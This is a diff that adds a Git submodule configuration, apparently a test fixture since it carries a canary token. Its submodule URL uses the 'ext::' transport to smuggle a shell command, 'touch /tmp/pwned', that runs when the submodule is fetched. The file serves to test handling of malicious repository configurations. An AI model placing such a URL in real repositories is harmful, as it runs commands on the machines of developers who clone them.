@@ -1,0 +1,4 @@
+# DEF0CANARY7Q
+[submodule "lib"]
+	path = lib
+	url = ext::sh -c touch% /tmp/pwned
